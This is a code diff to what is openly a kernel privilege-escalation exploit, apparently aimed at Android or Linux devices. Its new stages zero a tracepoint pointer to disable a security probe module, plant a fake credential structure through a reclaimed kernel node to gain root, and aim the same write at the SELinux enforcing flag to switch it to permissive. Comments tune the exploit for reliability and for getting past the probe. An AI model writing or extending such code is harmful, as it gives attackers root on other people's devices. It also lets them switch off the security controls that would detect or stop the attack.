@@ -58,6 +58,40 @@ namespace lsprivilege::session::backend {
             return value;
         }
 
+        /* vr.ko hangs a private probe off __tracepoint_sys_exit; zeroing the
+         * tracepoint funcs pointer de-tags it.  Harmless when no probe exists
+         * (funcs is already 0), so profiles only set the field where the
+         * guard is known to be present. */
+        StageResult w1_vr(ExploitSession &session) {
+            const profile::RouteGeometry &geometry = session.profile.values()->geometry;
+            if (!geometry.ptimer_sys_exit_tp_funcs_off ||
+                !*geometry.ptimer_sys_exit_tp_funcs_off) {
+                return StageResult::Continue;
+            }
+            const uint64_t target = image_address(*geometry.ptimer_sys_exit_tp_funcs_off) +
+                                    ptimer_slide();
+            const RetryPolicy policy{
+                .attempts = 3,
+                .failure_reason = "write failed",
+            };
+            if (retry_stage(
+                        policy, "W0: vr guard de-tag",
+                        [&](uint32_t) {
+                            return write_stage(
+                                    session, static_cast<uintptr_t>(target),
+                                    static_cast<int32_t>(memory::WriteMode::Zero),
+                                    "W0: vr guard");
+                        },
+                        [&] { return true; })) {
+                pr_success("W0: vr guard cleared\n");
+                return StageResult::Continue;
+            }
+            /* A live vr probe would trip the later plants; never continue
+             * blind. */
+            pr_error("W0: vr guard still armed; refusing W1\n");
+            return StageResult::Failed;
+        }
+
         StageResult w1(ExploitSession &session) {
             if (attack::check_selinux_off()) {
                 pr_success("SELinux already permissive\n");
@@ -161,32 +195,57 @@ namespace lsprivilege::session::backend {
             const uintptr_t target = static_cast<uintptr_t>(
                     task + profile::task_cred_off());
             victim::w2_stage_context context = {.pipes = pipes};
+            /* Baseline uid must be captured before the first cred write: the
+             * landed probe keys on uid change, not on uid == 0. */
+            if (!victim::capture_w2_baseline(&context)) {
+                pr_error("W2: baseline uid probe failed; child silent\n");
+                return StageResult::Failed;
+            }
             const RetryPolicy policy{
                 .attempts = session.profile.w2_attempts(),
                 .settle_usec = session.profile.w2_settle_us(),
                 .write_backoff_usec = session.profile.w2_settle_us(),
                 .failure_reason = "write failed",
             };
+            /* Upstream shape: one reclaim write per attempt — the fake cred
+             * IS the reclaimed node, and rb_erase sets task->cred to it. No
+             * kernel-side uid/euid repairs: those uids are pointer fragments
+             * by design; the worker normalizes them via setresuid(0,0,0)
+             * after fork. Every extra repair plant was an extra reclaim
+             * lottery that discarded an already-landed fake cred on miss. */
+            uint32_t control_fired = 0;
             const bool rooted = retry_stage(
                     policy, "W2: fake cred",
-                    [&](uint32_t) {
-                        if (!write_stage(session, target,
-                                         static_cast<int32_t>(
-                                                 memory::WriteMode::Credential),
-                                         "W2: fake cred")) {
-                            return false;
+                    [&](uint32_t attempt) {
+                        uintptr_t write_target = target;
+                        const char *what = "W2: fake cred";
+                        /* Diagnostic control: after two verified misses, aim
+                         * the identical mode-2 payload at the SELinux word.
+                         * pc = node address; its byte 7 is 0x00, so a landed
+                         * control flips enforcing to 0 (permissive). */
+                        if (attempt == 3) {
+                            const uint64_t enforcing_image = image_address(
+                                    session.profile.values()->offsets.selinux_enforcing);
+                            write_target = static_cast<uintptr_t>(
+                                    enforcing_image + ptimer_slide() - 7);
+                            what = "W2: control";
+                            control_fired = attempt;
+                            pr_warning("W2: control write at attempt %u\n", attempt);
                         }
-                        /* rb_erase dirties uid/gid at cred+8 with the target;
-                         * the standalone chain repairs it with one zero write. */
-                        const uint64_t planted = ptimer_last_plant();
-                        return !planted ||
-                               write_stage(
-                                       session,
-                                       static_cast<uintptr_t>(planted + 8),
-                                       static_cast<int32_t>(memory::WriteMode::Zero),
-                                       "W2: fake uid");
+                        return write_stage(session, write_target,
+                                           static_cast<int32_t>(
+                                                   memory::WriteMode::Credential),
+                                           what);
                     },
-                    [&] { return victim::verify_w2_stage(&context); });
+                    [&] { return victim::verify_w2_landed_stage(&context); });
+            if (!rooted && control_fired) {
+                if (attack::check_selinux_off())
+                    pr_error("W2 CONTROL: mode=2 write LANDED on a known target; "
+                             "leaked task pointer is the prime suspect\n");
+                else
+                    pr_error("W2 CONTROL: mode=2 write did not land even on a known "
+                             "target; mode-2 node shape/erase path suspect\n");
+            }
             if (rooted) {
                 chain.ever_rooted = 1;
                 /* The reclaimed pages carry stale timerqueue nodes; a keeper
@@ -332,6 +391,11 @@ namespace lsprivilege::session::backend {
                                          const char *debug_dir, bool force_attack,
                                          VictimChain &chain) {
         switch (run_setup(session, decoded, debug_dir, force_attack)) {
+            case StageResult::Failed: return StageResult::Failed;
+            case StageResult::Done: return StageResult::Done;
+            case StageResult::Continue: break;
+        }
+        switch (w1_vr(session)) {
             case StageResult::Failed: return StageResult::Failed;
             case StageResult::Done: return StageResult::Done;
             case StageResult::Continue: break;
